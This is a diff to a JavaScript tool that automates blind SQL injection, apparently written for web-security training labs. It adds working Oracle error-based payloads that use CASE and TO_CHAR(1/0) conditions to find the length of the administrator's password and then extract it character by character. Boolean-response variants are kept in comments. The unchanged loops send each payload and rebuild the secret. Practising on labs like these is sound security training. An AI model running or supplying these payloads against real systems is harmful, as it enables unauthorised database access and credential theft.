@@ -8,21 +8,40 @@ import { config } from "./config.js";
 */
 
 function buildLengthPayload(length) {
-    return `YOUR_BOOLEAN_LENGTH_CONDITION_${length}`;
-    //EXAMPLE: return `xyz' OR (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)=${length})='a`;
+
+    //* Lab 12: Blind SQL injection with conditional errors
+    return `xyz'||(SELECT CASE WHEN LENGTH(password)=${length} THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'`;
+    //TrackingId=xyz'||(SELECT CASE WHEN LENGTH(password)>3 THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+
+    /*-------------------------------------------------------*/
+    //*Lab 11: Blind SQL injection with conditional responses
+    //return `xyz' OR (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)=${length})='a`;
+
+    /*-------------------------------------------------------*/
+    //* template for any boolean-based blind SQLi
+    //return `YOUR_BOOLEAN_LENGTH_CONDITION_${length}`;
 }
 
 function buildCharacterPayload(position, char) {
-    return `YOUR_BOOLEAN_CHARACTER_CONDITION_${position}_${char}`;
-    //EXAMPLE: return `xyz' OR(SELECT SUBSTRING(password,${position},1) FROM users WHERE username='administrator')='${char}`;
+
+    //* Lab 12: Blind SQL injection with conditional errors
+    return `xyz'||(SELECT CASE WHEN SUBSTR(password,${position},1)='${char}' THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'`;
+    //xyz'||(SELECT CASE WHEN SUBSTR(password,2,1)='§a§' THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+
+    /*-------------------------------------------------------*/
+    //*Lab 11: Blind SQL injection with conditional responses
+    //return `xyz' OR(SELECT SUBSTRING(password,${position},1) FROM users WHERE username='administrator')='${char}`;
+
+    /*-------------------------------------------------------*/
+    //* template for any boolean-based blind SQLi
+    //return `YOUR_BOOLEAN_CHARACTER_CONDITION_${position}_${char}`;
 }
 
 export async function discoverLength() {
-
     console.log("Discovering length...");
 
     for (let i = 1; i <= config.maxLength; i++) {
-
+        
         const payload = buildLengthPayload(i);
         const result = await sendBooleanRequest(payload);
 
@@ -33,12 +52,10 @@ export async function discoverLength() {
             return i;
         }
     }
-
     throw new Error("Length not found within max range");
 }
 
 export async function extractValue(length) {
-
     console.log("Extracting value...");
     let extracted = "";
 
@@ -57,7 +74,6 @@ export async function extractValue(length) {
             }
         }
     }
-
     console.log("✔ Extraction complete");
     return extracted;
 }
